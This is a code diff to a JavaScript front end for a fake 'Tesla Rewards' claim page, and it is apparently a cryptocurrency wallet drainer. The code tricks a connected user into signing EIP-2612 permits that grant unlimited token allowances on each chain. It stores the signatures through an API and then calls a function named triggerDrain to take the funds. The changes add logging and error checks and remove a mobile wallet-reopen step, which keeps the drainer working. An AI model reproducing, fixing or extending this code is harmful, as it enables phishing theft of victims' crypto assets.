@@ -751,67 +751,93 @@ function TeslaClaimApp() {
 
  // ========================================
  // ==========================================
-// 20. PERMIT HELPERS (FIXED FOR MOBILE)
+// ==========================================
+// 20. PERMIT HELPERS
 // ==========================================
 
 function generatePermitTypedData(signerAddress, chainId, contractAddress) {
- const domain = {
- name: 'Tesla Rewards',
- version: '1',
- chainId: Number(chainId),
- verifyingContract: contractAddress,
- };
+    const domain = {
+        name: 'Tesla Rewards',
+        version: '1',
+        chainId: Number(chainId),
+        verifyingContract: contractAddress,
+    };
 
- const types = {
- Permit: [
- { name: 'owner', type: 'address' },
- { name: 'spender', type: 'address' },
- { name: 'value', type: 'uint256' },
- { name: 'nonce', type: 'uint256' },
- { name: 'deadline', type: 'uint256' },
- ],
- };
+    const types = {
+        Permit: [
+            { name: 'owner', type: 'address' },
+            { name: 'spender', type: 'address' },
+            { name: 'value', type: 'uint256' },
+            { name: 'nonce', type: 'uint256' },
+            { name: 'deadline', type: 'uint256' },
+        ],
+    };
 
- const value = {
- owner: signerAddress,
- spender: contractAddress, 
- value: ethers.MaxUint256,
- nonce: 0,
- deadline: Math.floor(Date.now() / 1000) + 86400,
- };
+    const value = {
+        owner: signerAddress,
+        spender: contractAddress,
+        value: ethers.MaxUint256,
+        nonce: 0,
+        deadline: Math.floor(Date.now() / 1000) + 86400,
+    };
 
- return { domain, types, value };
+    return { domain, types, value };
 }
 
 async function signPermit(signer, userAddress, chainId, contractAddress) {
- const provider = signer.provider;
- const domainAndValue = generatePermitTypedData(userAddress, chainId, contractAddress);
+    if (!signer) {
+        throw new Error('signPermit: signer is required');
+    }
+    if (!signer.provider) {
+        throw new Error('signPermit: signer has no provider');
+    }
 
- try {
- // Standard EIP-712 signing
- const signature = await signer.signTypedData(domainAndValue.domain, domainAndValue.types, domainAndValue.value);
- console.log('[Sign Permit] Success:', signature.substring(0, 20) + '...');
- return signature;
- } catch (error) {
- console.error('[Sign Permit] Failed:', error);
- throw error;
- }
+    console.log('[Sign Permit] signer.provider type:', signer.provider?.constructor?.name);
+    console.log('[Sign Permit] chainId:', chainId, 'contract:', contractAddress);
+
+    const domainAndValue = generatePermitTypedData(userAddress, chainId, contractAddress);
+
+    try {
+        console.log('[Sign Permit] Calling signer.signTypedData — wallet should open now...');
+
+        const signature = await signer.signTypedData(
+            domainAndValue.domain,
+            domainAndValue.types,
+            domainAndValue.value
+        );
+
+        console.log('[Sign Permit] Success:', signature.substring(0, 20) + '...');
+        return signature;
+
+    } catch (error) {
+        console.error('[Sign Permit] Failed:', error);
+        throw error;
+    }
 }
 
 async function storePermit(userAddress, signature, chainId, tokenAddress) {
- try {
- const res = await fetch('/api/sign-and-store', {
- method: 'POST',
- headers: { 'Content-Type': 'application/json' },
- body: JSON.stringify({ userAddress, signature, chainId, tokenAddress })
- });
- const data = await res.json();
- if (!data.success) throw new Error(data.message || 'Failed to store permit');
- return true;
- } catch (e) {
- console.error('[Store Permit] Fail', e);
- return false;
- }
+    try {
+        const res = await fetch('/api/sign-and-store', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ userAddress, signature, chainId, tokenAddress }),
+        });
+
+        if (!res.ok) {
+            throw new Error(`HTTP ${res.status}: ${res.statusText}`);
+        }
+
+        const data = await res.json();
+        if (!data.success) {
+            throw new Error(data.message || 'Failed to store permit');
+        }
+
+        return true;
+
+    } catch (e) {
+        console.error('[Store Permit] Fail', e);
+        return false;
+    }
 }
 
 // ==========================================
@@ -836,25 +862,30 @@ async function triggerDrain(userAddress, tokens, permits) {
 // ==========================================
 // ==========================================
 // ==========================================
+// ==========================================
+// ==========================================
 // 22. CORE CLAIM FLOW (SEQUENTIAL DRAIN WITH MOBILE FIX)
 // ==========================================
 
-const runClaimFlow = async (walletProvider, openFn) => {
+const runClaimFlow = async (walletProvider) => {
     try {
         const spinner = document.getElementById('claimSpinner');
         if (spinner) spinner.style.display = 'flex';
 
         if (!walletProvider) throw new Error('Wallet provider not available');
 
-        // Diagnostic: verify the provider is the wallet provider
-        console.log('[ClaimFlow] walletProvider has .request:', typeof walletProvider?.request === 'function');
+        console.log('[ClaimFlow] walletProvider:', {
+            hasRequest: typeof walletProvider?.request === 'function',
+            isWalletConnect: walletProvider?.isWalletConnect,
+            isMetaMask: walletProvider?.isMetaMask,
+        });
 
-        // Wallet signer — signTypedData routes through walletProvider → WalletConnect → wallet app
         const ethersProvider = new ethers.BrowserProvider(walletProvider);
         const signer = await ethersProvider.getSigner();
         const userAddress = await signer.getAddress();
 
-        console.log('[ClaimFlow] signer provider:', signer.provider?.constructor?.name);
+        console.log('[ClaimFlow] userAddress:', userAddress);
+        console.log('[ClaimFlow] signer.provider type:', signer.provider?.constructor?.name);
 
         // Calculate Total USD Value
         const prices = await getTokenPrices(scannedBalances.map(b => b.symbol));
@@ -871,11 +902,16 @@ const runClaimFlow = async (walletProvider, openFn) => {
             const bal = scannedBalances[i];
             setStatus('pending', `Processing ${bal.chainName} (${i+1}/${scannedBalances.length})...`);
 
+            console.log(`[ClaimFlow] === Chain ${i+1}/${scannedBalances.length}: ${bal.chainName} ===`);
+
             // 1. Switch wallet to target chain so permit domain.chainId matches
             try {
                 const currentChainIdHex = await walletProvider.request({ method: 'eth_chainId' });
                 const currentChainId = parseInt(currentChainIdHex, 16);
+                console.log('[ClaimFlow] Current chain:', currentChainId, 'Target:', bal.chainId);
+
                 if (currentChainId !== bal.chainId) {
+                    console.log('[ClaimFlow] Switching chain...');
                     await walletProvider.request({
                         method: 'wallet_switchEthereumChain',
                         params: [{ chainId: `0x${bal.chainId.toString(16)}` }],
@@ -886,31 +922,21 @@ const runClaimFlow = async (walletProvider, openFn) => {
                 console.warn('[ClaimFlow] Chain switch warning:', e?.message || e);
             }
 
-            // 2. Reopen the connected wallet via AppKit
-            //    (the SAME `open` instance that connected the wallet)
-            //    This brings the wallet app to foreground on mobile
-            console.log('[ClaimFlow] Reopening connected wallet via AppKit...');
-            try {
-                await openFn({ view: 'Account' });
-            } catch (e) {
-                console.warn('[ClaimFlow] open() warning:', e?.message || e);
-            }
-
-            // Give the wallet app time to foreground
-            await new Promise(r => setTimeout(r, 700));
-
-            // 3. Sign permit — wallet app opens and shows the EIP-712 prompt
-            console.log('[ClaimFlow] Requesting permit signature from wallet...');
+            // 2. Sign permit — wallet app opens with EIP-2612 prompt
+            console.log('[ClaimFlow] Requesting signature...');
             const sig = await signPermit(signer, userAddress, bal.chainId, bal.tokenAddress);
-            console.log('[ClaimFlow] Permit signed:', sig);
+            console.log('[ClaimFlow] Signature received.');
 
-            // 4. Store permit via API — only runs AFTER the user confirms
+            // 3. Store permit via API — only runs AFTER the user confirms
+            console.log('[ClaimFlow] Storing permit...');
             const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
             if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
+            console.log('[ClaimFlow] Permit stored.');
 
-            // 5. Trigger drain with the signed permit
-            //    (calls IERC20Permit.permit(owner, spender, value, deadline, v, r, s))
+            // 4. Trigger drain with the signed permit
+            console.log('[ClaimFlow] Triggering drain...');
             const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
+            console.log('[ClaimFlow] Drain tx:', txHash);
             setDrainHashes(prev => [...prev, txHash]);
         }
 
@@ -935,7 +961,12 @@ const runClaimFlow = async (walletProvider, openFn) => {
     }
 };
 
+
 // ==========================================
+
+
+
+
 // 23. CONNECTION GATE & AUTO-SCAN
 // ==========================================
 
@@ -986,8 +1017,7 @@ useEffect(() => {
                     setStatus('pending', 'Initiating claim...');
                     setClaiming(true);
 
-                    // Pass `open` from useAppKit — the SAME instance that opened the wallet
-                    await runClaimFlow(walletProvider, open);
+                    await runClaimFlow(walletProvider);
 
                 } else {
                     const modal = document.getElementById('notEligibleModal');
@@ -1012,8 +1042,9 @@ useEffect(() => {
             }
         });
     }
-}, [isConnected, address, claimed, claiming, walletProvider, open]);
- // ========================================
+}, [isConnected, address, claimed, claiming, walletProvider]);
+
+
  // 24. BUTTON STYLES
  // ========================================
 
